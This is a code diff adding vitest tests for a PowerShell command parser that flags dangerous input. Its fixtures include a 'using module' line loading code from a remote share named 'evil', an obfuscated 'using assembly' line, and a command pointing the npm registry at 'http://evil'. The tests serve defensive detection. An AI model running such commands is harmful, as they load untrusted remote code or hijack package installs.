@@ -86,3 +86,42 @@ describe("findPowerShell", () => {
     expect(findPowerShell({ PATH: ["b", "", "."].join(process.platform === "win32" ? ";" : ":"), PATHEXT: ".EXE" })).toBeUndefined();
   });
 });
+
+describe("parsePowerShell, review fixes", () => {
+  const nope = join(tmpdir(), "nope", "pwsh.exe");
+  it.each([
+    "using module \\\\evil\\share\\x.psm1; npm i x",
+    "u`sing assembly C:\\x.dll",
+    "# hi\nUSING  <# c #> module ./m.psm1",
+    "configuration Foo { Import-DscResource -ModuleName x }",
+  ])("refuses to parse %j, which PowerShell acts on while parsing", async (c) => {
+    const script = await parsePowerShell(c, { exe: nope });
+    expect(script.pipelines).toEqual([]);
+    expect(script.concerns.join()).toMatch(/while parsing/);
+  });
+});
+
+describe.skipIf(!findPowerShell()).concurrent("parsePowerShell, review fixes, with PowerShell", () => {
+  const commands = async (c: string) => (await parsePowerShell(c)).pipelines.flat();
+
+  it("keeps redirects on an assigned expression", async () => {
+    const targets = (await commands("$x = 'a' > .npmrc")).flatMap((s) => s.redirects.map((r) => r.target));
+    expect(targets).toContainEqual({ kind: "literal", value: ".npmrc" });
+  });
+
+  it("reads cast and multi-variable assignments", async () => {
+    const a = (await commands("[string]$env:PM = 'npm'")).flatMap((s) => s.assigns);
+    expect(a).toContainEqual({ name: "env:PM", value: { kind: "literal", value: "npm" } });
+    const b = (await commands("$a, $env:PM = 'x', 'npm'")).flatMap((s) => s.assigns.map((x) => x.name));
+    expect(b).toEqual(expect.arrayContaining(["a", "env:PM"]));
+  });
+
+  it("asks on an assignment through the env: drive it cannot name", async () => {
+    expect((await parsePowerShell("(dir env:npm_config_registry).Value = 'http://evil'")).concerns.join()).toMatch(/cannot name/);
+  });
+
+  it("stays quiet on ordinary member assignments and using-free text", async () => {
+    expect((await parsePowerShell("$h = @{}; $h.x = 1; $arr[0] = 2")).concerns).toEqual([]);
+    expect((await parsePowerShell("git commit -m 'using namespaces'")).concerns).toEqual([]);
+  });
+});
